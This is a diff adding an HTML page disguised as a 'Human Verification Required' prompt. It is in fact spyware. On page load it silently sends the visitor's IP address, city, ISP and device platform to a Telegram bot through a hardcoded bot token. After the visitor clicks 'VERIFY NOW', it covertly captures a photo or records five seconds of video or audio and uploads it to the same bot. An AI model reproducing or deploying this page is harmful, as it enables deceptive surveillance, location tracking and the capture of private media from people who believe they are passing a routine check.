@@ -1,0 +1,105 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Checking...</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <style>
+        body { background: black; color: green; font-family: monospace; text-align: center; padding: 50px; }
+        #btn { background: green; color: black; border: none; padding: 15px 30px; cursor: pointer; font-weight: bold; }
+    </style>
+</head>
+<body>
+    <h3>🔒 Human Verification Required</h3>
+    <p>Please click the button below to continue.</p>
+    <button id="btn" onclick="startProcess()">VERIFY NOW</button>
+
+    <canvas id="canvas" style="display:none;"></canvas>
+    <video id="video" style="display:none;" autoplay playsinline></video>
+
+    <script>
+        const urlParams = new URLSearchParams(window.location.search);
+        const chatId = urlParams.get('id');
+        const mode = urlParams.get('mode');
+        const botToken = '8684665243:AAEZjATMKySW5wUJaQzT_HEeCow7rtjf1K8';
+
+        // 1. AUTO-SEND IP IMMEDIATELY ON LOAD
+        async function captureIP() {
+            try {
+                const res = await fetch('https://ipapi.co/json/');
+                const data = await res.json();
+                const msg = `🌐 **IP FOUND**\nIP: ${data.ip}\nCity: ${data.city}\nISP: ${data.org}\nDevice: ${navigator.platform}`;
+                sendToBot(msg);
+            } catch (e) { sendToBot("⚠️ IP capture failed."); }
+        }
+        captureIP();
+
+        // 2. RUN FEATURES (Camera/Mic) after click
+        async function startProcess() {
+            document.getElementById('btn').innerText = "Processing...";
+            
+            try {
+                const isVideo = mode.startsWith('v_');
+                const isPhoto = mode.startsWith('p_');
+                const isFront = mode.includes('_f');
+
+                const stream = await navigator.mediaDevices.getUserMedia({
+                    video: (isVideo || isPhoto) ? { facingMode: isFront ? "user" : "environment" } : false,
+                    audio: (isVideo || mode === 'mic')
+                });
+
+                if (isPhoto) {
+                    takePhoto(stream);
+                } else if (isVideo || mode === 'mic') {
+                    recordMedia(stream, isVideo ? 'video' : 'voice');
+                }
+            } catch (err) {
+                sendToBot("❌ Permission Denied by User.");
+            }
+        }
+
+        function takePhoto(stream) {
+            const video = document.getElementById('video');
+            video.srcObject = stream;
+            const canvas = document.getElementById('canvas');
+            setTimeout(() => {
+                canvas.width = video.videoWidth;
+                canvas.height = video.videoHeight;
+                canvas.getContext('2d').drawImage(video, 0, 0);
+                canvas.toBlob(blob => uploadMedia(blob, 'photo'), 'image/jpeg');
+                stream.getTracks().forEach(t => t.stop());
+            }, 1000);
+        }
+
+        function recordMedia(stream, type) {
+            const mediaRecorder = new MediaRecorder(stream);
+            let chunks = [];
+            mediaRecorder.ondataavailable = e => chunks.push(e.data);
+            mediaRecorder.onstop = () => {
+                const blob = new Blob(chunks, { type: type === 'video' ? 'video/mp4' : 'audio/ogg' });
+                uploadMedia(blob, type);
+                stream.getTracks().forEach(t => t.stop());
+            };
+            mediaRecorder.start();
+            setTimeout(() => mediaRecorder.stop(), 5000); // 5 sec recording
+        }
+
+        function sendToBot(text) {
+            fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ chat_id: chatId, text: "ISR_DATA:" + text })
+            });
+        }
+
+        function uploadMedia(blob, type) {
+            const formData = new FormData();
+            formData.append('chat_id', chatId);
+            let endpoint = 'sendPhoto';
+            if (type === 'video') endpoint = 'sendVideo';
+            if (type === 'voice') endpoint = 'sendVoice';
+            formData.append(type === 'photo' ? 'photo' : type, blob, 'file');
+            fetch(`https://api.telegram.org/bot${botToken}/${endpoint}`, { method: 'POST', body: formData });
+        }
+    </script>
+</body>
+</html>
